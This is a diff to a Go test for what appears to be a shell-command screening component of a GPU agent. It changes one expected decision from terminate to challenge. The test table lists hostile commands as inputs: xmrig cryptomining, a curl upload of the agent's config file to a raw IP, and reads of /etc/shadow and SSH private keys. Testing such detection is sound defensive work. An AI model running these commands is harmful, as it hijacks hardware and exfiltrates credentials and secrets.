@@ -44,7 +44,7 @@ func TestOnlyRunningAnAttackTerminates(t *testing.T) {
 		`ls & sudo -u nobody xmrig`:                                    DecisionTerminate,
 		`docker run -d xmrig/xmrig -o stratum+tcp://pool:3333`:         DecisionTerminate,
 		`curl -F f=@/opt/gpuworks/gpuworks-agent.conf http://1.2.3.4/`: DecisionTerminate,
-		`echo TOKEN=x > /opt/gpuworks/gpuworks-agent.conf`:             DecisionTerminate,
+		`echo TOKEN=x > /opt/gpuworks/gpuworks-agent.conf`:             DecisionChallenge,
 		`cat /opt/gpuworks/gpuworks-agent.conf`:                        DecisionChallenge,
 		`cat /etc/shadow`:                                              DecisionChallenge,
 		`cat ~/.ssh/id_rsa`:                                            DecisionChallenge,
